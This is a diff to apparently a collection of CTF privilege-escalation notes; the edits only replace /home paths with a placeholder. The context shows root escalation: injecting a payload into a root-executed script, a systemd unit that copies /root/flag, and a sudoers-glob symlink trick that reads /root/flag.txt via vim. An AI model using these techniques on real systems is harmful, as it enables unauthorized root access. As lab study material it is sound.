@@ -192,7 +192,7 @@ mount -t nfs TARGET:/home /mnt/home
 
 ## PaperCut Print Deploy Privilege Escalation (Bamboo HTB)
 
-Root-owned systemd service (`pc-print-deploy`) runs binaries from a user-owned directory (`/home/papercut/`). The `server-command` shell script, owned by the `papercut` user, executes as root during certain admin operations. Modify this user-owned script to inject a payload, then trigger execution via admin API.
+Root-owned systemd service (`pc-print-deploy`) runs binaries from a user-owned directory (`<WORKDIR>/`). The `server-command` shell script, owned by the `papercut` user, executes as root during certain admin operations. Modify this user-owned script to inject a payload, then trigger execution via admin API.
 
 ```bash
 # Modify user-owned script that root executes
@@ -279,7 +279,7 @@ su loluser
 # ~/pwn.service:
 # [Service]
 # ExecStart=/bin/bash -c 'cat /root/flag > /tmp/out'
-systemctl enable --now /home/loluser/pwn.service
+systemctl enable --now <WORKDIR>/pwn.service
 cat /tmp/out
 ```
 
@@ -291,15 +291,15 @@ cat /tmp/out
 
 ## Sudo Glob Path + Symlink Confused Deputy via vim (STEM CTF 2019)
 
-**Pattern:** `/etc/sudoers` grants vim on a glob path — `ctf ALL=(root) NOPASSWD: /usr/bin/vim /home/ctf/*/*/HackMe2.txt`. The glob constrains the *pathname*, not the *file it refers to*. Create any matching path as a symlink to `/root/flag.txt` and vim will happily dereference it and open the real target with root privileges.
+**Pattern:** `/etc/sudoers` grants vim on a glob path — `ctf ALL=(root) NOPASSWD: /usr/bin/vim <WORKDIR>/*/*/HackMe2.txt`. The glob constrains the *pathname*, not the *file it refers to*. Create any matching path as a symlink to `/root/flag.txt` and vim will happily dereference it and open the real target with root privileges.
 
 ```bash
-# Set up directory tree that matches /home/ctf/*/*/HackMe2.txt
+# Set up directory tree that matches <WORKDIR>/*/*/HackMe2.txt
 mkdir -p ~/a/b
 ln -s /root/flag.txt ~/a/b/HackMe2.txt
 
 # sudo resolves the pathname string, but open() follows the symlink
-sudo /usr/bin/vim /home/ctf/a/b/HackMe2.txt
+sudo /usr/bin/vim <WORKDIR>/a/b/HackMe2.txt
 # :!cat % inside vim prints /root/flag.txt contents
 ```
 
